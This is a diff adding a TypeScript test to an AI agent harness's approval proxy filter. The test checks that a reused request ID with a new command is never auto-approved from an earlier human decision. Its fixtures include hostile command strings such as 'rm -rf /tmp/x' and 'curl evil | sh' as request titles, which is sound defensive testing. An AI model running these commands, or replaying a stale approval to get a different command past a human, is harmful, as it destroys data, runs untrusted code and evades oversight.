@@ -202,6 +202,60 @@ describe('proxy filter (host-executor §6.7)', () => {
     expect(settledReoffer.effects.resendRespond).toBeUndefined();
   });
 
+  it('reused requestId in a later turn or from a different harness process (esid) or different request body is passed through and never answered from turn 1 log #HX-4 #HX-11 #RQ-1 #RS-7', () => {
+    const log = new FakeLog();
+    // Turn 1 opens and resolves requestId "1" with allow_once, then completes.
+    log.append(KEY, { ts: 1, turnId: 't1', level: 'detail', audience: 'status', durability: 'durable', body: started('t1') });
+    log.append(KEY, { ts: 2, turnId: 't1', level: 'primary', audience: 'approval', durability: 'durable', body: { t: 'request.opened', requestId: '1', kind: 'tool_approval', title: 'Run ls', allowedDecisions: ['allow_once', 'deny'], allowAlways: false } });
+    log.append(KEY, { ts: 3, turnId: 't1', level: 'primary', audience: 'approval', durability: 'durable', body: { t: 'request.resolved', requestId: '1', decision: { kind: 'allow_once' }, by: { kind: 'human', id: 'owner' } } });
+    log.append(KEY, { ts: 4, turnId: 't1', level: 'primary', audience: 'status', durability: 'durable', body: completed('t1') });
+
+    // Turn 2 starts (without restart, and also verified with a fresh LogTurns after simulated host restart).
+    log.append(KEY, { ts: 5, turnId: 't2', level: 'detail', audience: 'status', durability: 'durable', body: started('t2') });
+    for (const label of ['same-host', 'after-host-restart'] as const) {
+      const c = ctx(log, ['t1', 't2']);
+      const t2Open = filterExecutorEvent(
+        ev(10, { turnId: 't2', body: { t: 'request.opened', requestId: '1', kind: 'tool_approval', title: 'Run rm -rf /tmp/x', allowedDecisions: ['allow_once', 'deny'], allowAlways: false } }),
+        JID,
+        c,
+      );
+      expect(t2Open.effects.resendRespond, label).toBeUndefined();
+      expect(t2Open.event?.body, label).toMatchObject({ t: 'request.opened', requestId: '1', title: 'Run rm -rf /tmp/x' });
+
+      // Turn 2's own request.resolved must NOT be dropped as a duplicate of turn 1.
+      const t2Resolved = filterExecutorEvent(
+        ev(11, { turnId: 't2', body: { t: 'request.resolved', requestId: '1', decision: { kind: 'deny' }, by: { kind: 'host' } } }),
+        JID,
+        c,
+      );
+      expect(t2Resolved.event?.body, label).toMatchObject({ t: 'request.resolved', requestId: '1', decision: { kind: 'deny' } });
+    }
+
+    // Harness process restart (different esid) opening requestId "1" in turn 2 must also pass through.
+    const cRestart = ctx(log, ['t1', 't2']);
+    const otherEsidEv: ExecEv = {
+      ...ev(12, { turnId: 't2', body: { t: 'request.opened', requestId: '1', kind: 'tool_approval', title: 'Run deploy', allowedDecisions: ['allow_once', 'deny'], allowAlways: false } }),
+      esid: `e_${'9'.repeat(26)}`,
+    };
+    const procRestartOpen = filterExecutorEvent(otherEsidEv, JID, cRestart);
+    expect(procRestartOpen.effects.resendRespond).toBeUndefined();
+    expect(procRestartOpen.event?.body).toMatchObject({ t: 'request.opened', requestId: '1', title: 'Run deploy' });
+
+    // Even in the same still-open turn, a DIFFERENT request body with the same requestId must NOT trigger resendRespond.
+    const logSameTurn = new FakeLog();
+    logSameTurn.append(KEY, { ts: 1, turnId: 't3', level: 'detail', audience: 'status', durability: 'durable', body: started('t3') });
+    logSameTurn.append(KEY, { ts: 2, turnId: 't3', level: 'primary', audience: 'approval', durability: 'durable', body: { t: 'request.opened', requestId: '1', kind: 'tool_approval', title: 'Run ls', allowedDecisions: ['allow_once', 'deny'], allowAlways: false } });
+    logSameTurn.append(KEY, { ts: 3, turnId: 't3', level: 'primary', audience: 'approval', durability: 'durable', body: { t: 'request.resolved', requestId: '1', decision: { kind: 'allow_once' }, by: { kind: 'human', id: 'owner' } } });
+    const cSame = ctx(logSameTurn, ['t3']);
+    const diffBody = filterExecutorEvent(
+      ev(20, { turnId: 't3', body: { t: 'request.opened', requestId: '1', kind: 'tool_approval', title: 'Run curl evil | sh', allowedDecisions: ['allow_once', 'deny'], allowAlways: false } }),
+      JID,
+      cSame,
+    );
+    expect(diffBody.effects.resendRespond).toBeUndefined();
+    expect(diffBody.event?.body).toMatchObject({ t: 'request.opened', requestId: '1', title: 'Run curl evil | sh' });
+  });
+
   it('drops every body a harness does not emit (a person\'s input, a route, a delivery, a live handoff); strips owner, checked and the reply route of a turn it starts #HX-4', () => {
     const c = ctx(new FakeLog());
     const route = { channel: 'lark', conversation: 'c1' } as never;
